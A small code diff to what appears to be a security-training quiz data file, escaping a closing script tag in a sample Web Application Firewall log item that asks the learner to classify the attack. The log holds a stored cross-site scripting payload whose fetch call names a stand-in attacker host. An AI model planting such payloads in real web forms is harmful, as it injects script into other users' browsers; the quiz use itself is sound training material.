@@ -877,7 +877,7 @@ const DATA = {
     },
     {
       source: "Web Application Firewall (WAF)",
-      log: `client_ip=45.33.12.90 method=POST uri=/comment body="user=<script>fetch('http://evil.co)</script>"`,
+       log: `client_ip=45.33.12.90 method=POST uri=/comment body="user=<script>fetch('http://evil.co)<\/script>"`,
       options: [
         "Stored Cross-Site Scripting (XSS)",
         "LDAP Injection",
